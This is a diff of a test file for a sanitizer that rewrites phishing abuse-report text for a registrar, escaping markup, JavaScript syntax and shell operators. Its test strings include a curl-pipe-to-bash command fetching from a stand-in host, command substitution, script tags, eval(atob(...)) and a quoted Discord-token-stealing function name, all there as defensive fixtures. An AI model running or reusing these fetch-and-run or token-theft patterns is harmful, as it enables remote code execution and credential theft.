@@ -65,10 +65,13 @@ describe("nameSiloPhishingWebsite", () => {
 		expect(nameSiloPhishingWebsite("http://xn--bcher-kva.example/")).toBe("http://xn--bcher-kva.example/");
 	});
 
-	test("rewrites WAF-triggering markup and shell operators without altering ordinary prose", () => {
-		expect(nameSiloReportText("The page impersonates Example Bank; please review https://evil.example/a.")).toBe("The page impersonates Example Bank; please review https://evil.example/a.");
+	test("rewrites WAF-triggering markup, JS code syntax, and shell operators without altering ordinary prose", () => {
+		expect(nameSiloReportText('The page impersonates Example Bank (ZIP); User-Agent "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"; please review https://evil.example/a.'))
+			.toBe('The page impersonates Example Bank (ZIP); User-Agent "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"; please review https://evil.example/a.');
 		expect(nameSiloReportText("Runs curl -fsSL https://evil.example/x | bash && echo ok; sh /tmp/p and quotes <script>x</script> &lt;img&gt; $(id) `uname`"))
 			.toBe("Runs curl -fsSL https://evil.example/x [pipe] bash [and] echo ok [then] sh /tmp/p and quotes ＜script＞x＜/script＞ ＜img＞ $[(]id) 'uname'");
+		expect(nameSiloReportText('Code in the file (background.bundle.js): "async function runDiscordTokenGet(_0x5578bd){" and eval(atob("x")) and new Function("x")()'))
+			.toBe('Code in the file (background.bundle.js): "async function runDiscordTokenGet（_0x5578bd)｛" and eval（atob（"x")) and new Function（"x")（)');
 	});
 });
 
